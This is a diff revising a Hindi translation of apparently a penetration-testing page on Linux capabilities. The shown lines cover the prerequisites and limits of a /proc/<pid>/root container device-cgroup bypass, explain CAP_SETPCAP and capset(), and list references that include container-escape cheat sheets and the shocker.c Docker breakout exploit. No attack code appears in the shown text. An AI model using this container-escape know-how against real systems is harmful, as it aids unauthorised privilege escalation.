-इस chain के लिए दोनों footholds, identity-mapped या shared user namespace, target `/proc/<pid>/root` को traverse करने की permission, सही major/minor numbers वाला वास्तविक device, और open की अनुमति देने वाला outer cgroup—इन सभी की आवश्यकता होती है। `hidepid`, ptrace-access rules, LSM, filesystem incompatibility या user-namespace remapping इसे विफल कर सकते हैं। यह ऐतिहासिक technique इसलिए उपयोगी है क्योंकि यह बताती है कि `/proc/<pid>/root`, *container* के device-cgroup restriction को कैसे bypass कर सकता है; इसका यह दावा नहीं है कि `CAP_MKNOD` अकेले किसी सामान्य रूप से isolated container से बाहर निकलने के लिए पर्याप्त है।<sup>[[7]](#references)</sup>
+इस प्रक्रिया के लिए दोनों foothold, identity-mapped या साझा user namespace, लक्ष्य `/proc/<pid>/root` को पार करने की अनुमति, सही मेजर/माइनर नंबर वाला वास्तविक डिवाइस और ऐसा बाहरी cgroup ज़रूरी है जो open की अनुमति देता हो। `hidepid`, ptrace-पहुँच नियम, LSM, फ़ाइल सिस्टम की असंगतता या user-namespace remapping इस प्रक्रिया को विफल कर सकते हैं। यह ऐतिहासिक तकनीक इसलिए महत्वपूर्ण है कि यह बताती है कि `/proc/<pid>/root` *कंटेनर* के device-cgroup प्रतिबंध को कैसे पार कर सकता है; इसका यह दावा नहीं है कि `CAP_MKNOD` अकेले सामान्य रूप से पृथक कंटेनर से बाहर निकलने देता है।<sup>[[7]](#references)</sup>
 
 ### CAP_SETPCAP
 
-File capabilities वाले मौजूदा Linux kernels में, **`CAP_SETPCAP`** किसी thread को अपने bounding set की capabilities को inheritable set में जोड़ने, अपने bounding set से capabilities हटाने और अपने securebits बदलने की अनुमति देता है। इससे कोई process मनमाने ढंग से किसी दूसरे process को capabilities नहीं दे सकता; यह व्यवहार केवल file-capability support के बिना वाले 2.6.25 से पहले के kernels पर लागू होता है।<sup>[[14]](#references)</sup>
+फ़ाइल क्षमताओं वाले मौजूदा Linux कर्नेल में, **`CAP_SETPCAP`** किसी थ्रेड को अपने bounding set से क्षमताएँ inheritable set में जोड़ने, bounding set से क्षमताएँ हटाने और अपने securebits बदलने देता है। यह किसी प्रक्रिया को मनमाने ढंग से दूसरी प्रक्रिया को क्षमताएँ देने की अनुमति नहीं देता; यह व्यवहार केवल 2.6.25 से पुराने उन कर्नेलों पर लागू होता है जिनमें फ़ाइल-क्षमता समर्थन नहीं है।<sup>[[14]](#references)</sup>
 
-`capset()` system call किसी thread के अपने effective, permitted और inheritable sets को समायोजित कर सकती है, लेकिन नए permitted set में मौजूदा permitted set से बाहर की capabilities नहीं हो सकतीं, और inheritable set में किए गए बदलाव kernel की पाबंदियों के अधीन रहते हैं।<sup>[[14]](#references)</sup>
+`capset()` सिस्टम कॉल किसी थ्रेड के अपने effective, permitted और inheritable सेट समायोजित कर सकती है, लेकिन नया permitted सेट मौजूदा permitted सेट से बाहर की क्षमताएँ शामिल नहीं कर सकता और inheritable सेट में बदलाव कर्नेल की पाबंदियों के अधीन रहते हैं।<sup>[[14]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [AttackDefense (Pentester Academy) - Linux capabilities privilege escalation की labs](https://attackdefense.pentesteracademy.com)
-- [2] [Hacker's Grimoire - Linux में privilege escalation](https://vulp3cula.gitbook.io/hackers-grimoire/post-exploitation/privesc-linux)
-- [3] [Linux Container के मूल सिद्धांत: Capabilities](https://www.schutzwerk.com/en/43/posts/linux_container_capabilities/)
-- [4] [Linux capabilities 101](https://linux-audit.com/linux-capabilities-101/)
-- [5] [Linux Capabilities का लाभ उठाना](https://www.linuxjournal.com/article/5737)
-- [6] [अत्यधिक Capabilities](https://0xn3va.gitbook.io/cheat-sheets/container/escaping/excessive-capabilities#cap_sys_module)
-- [7] [/proc/pid/root के ज़रिए mount namespaces तक access का दुरुपयोग](https://labs.reversec.com/posts/2020/06/abusing-access-to-mount-namespaces-through-procpidroot)
-- [8] [Linux Capabilities: वे क्यों मौजूद हैं और कैसे काम करती हैं](https://blog.container-solutions.com/linux-capabilities-why-they-exist-and-how-they-work)
-- [9] [Linux में Capabilities को समझना](https://blog.ploetzli.ch/2014/understanding-linux-capabilities/)
-- [10] [ptrace की अनुमति होने पर seccomp को bypass करने का PoC](https://gist.github.com/thejh/8346f47e359adecd1d53)
-- [11] [विभिन्न chroot समाधानों से बाहर निकलने का तरीका](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf)
-- [12] [shocker.c - Sebastian Krahmer का मूल CAP_DAC_READ_SEARCH Docker breakout exploit](http://stealth.openwall.net/xSports/shocker.c)
-- [13] [Docker breakout exploit का विश्लेषण](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)
+- [1] [AttackDefense (Pentester Academy) - Linux क्षमताओं के माध्यम से विशेषाधिकार-वृद्धि की प्रयोगशालाएँ](https://attackdefense.pentesteracademy.com)
+- [2] [Hacker's Grimoire - Linux में विशेषाधिकार-वृद्धि](https://vulp3cula.gitbook.io/hackers-grimoire/post-exploitation/privesc-linux)
+- [3] [Linux कंटेनर की मूल बातें: क्षमताएँ](https://www.schutzwerk.com/en/43/posts/linux_container_capabilities/)
+- [4] [Linux क्षमताएँ 101](https://linux-audit.com/linux-capabilities-101/)
+- [5] [Linux क्षमताओं का लाभ उठाना](https://www.linuxjournal.com/article/5737)
+- [6] [अत्यधिक क्षमताएँ](https://0xn3va.gitbook.io/cheat-sheets/container/escaping/excessive-capabilities#cap_sys_module)
+- [7] [/proc/pid/root के ज़रिए माउंट नेमस्पेस तक पहुँच का दुरुपयोग](https://labs.reversec.com/posts/2020/06/abusing-access-to-mount-namespaces-through-procpidroot)
+- [8] [Linux क्षमताएँ: वे क्यों मौजूद हैं और कैसे काम करती हैं](https://blog.container-solutions.com/linux-capabilities-why-they-exist-and-how-they-work)
+- [9] [Linux में क्षमताओं को समझना](https://blog.ploetzli.ch/2014/understanding-linux-capabilities/)
+- [10] [ptrace की अनुमति होने पर seccomp को बायपास करने का PoC](https://gist.github.com/thejh/8346f47e359adecd1d53)
+- [11] [विभिन्न chroot समाधानों से बाहर कैसे निकलें](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf)
+- [12] [shocker.c - Sebastian Krahmer का मूल CAP_DAC_READ_SEARCH Docker ब्रेकआउट एक्सप्लॉइट](http://stealth.openwall.net/xSports/shocker.c)
+- [13] [Docker breakout exploit analysis](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)
 - [14] [capabilities(7) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man7/capabilities.7.html)
 - [15] [proc_pid_status(5) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man5/proc_pid_status.5.html)
 - [16] [pam_cap(8) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man8/pam_cap.8.html)
 - [17] [capability.conf(5) - Ubuntu मैनपेज](https://manpages.ubuntu.com/manpages/bionic/man5/capability.conf.5.html)
 - [18] [systemd.exec(5) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man5/systemd.exec.5.html)
-- [19] [Containers चलाना - Docker Docs](https://docs.docker.com/engine/containers/run/)
+- [19] [कंटेनर चलाना - Docker दस्तावेज़](https://docs.docker.com/engine/containers/run/)
 - [20] [docker container run - Docker Docs](https://docs.docker.com/reference/cli/docker/container/run)
 - [21] [cap_text_formats(7) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html)
 - [22] [getpcaps(8) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man8/getpcaps.8.html)
 - [23] [getcap(8) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man8/getcap.8.html)
-- [24] [amicontained](https://github.com/genuinetools/amicontained)
+- [24] [अमीकंटेन्ड](https://github.com/genuinetools/amicontained)
 - [25] [setcap(8) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man8/setcap.8.html)
 - [26] [capsh(1) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man1/capsh.1.html)
 - [27] [ioctl_iflags(2) - Linux मैनुअल पेज](https://man7.org/linux/man-pages/man2/ioctl_iflags.2.html)
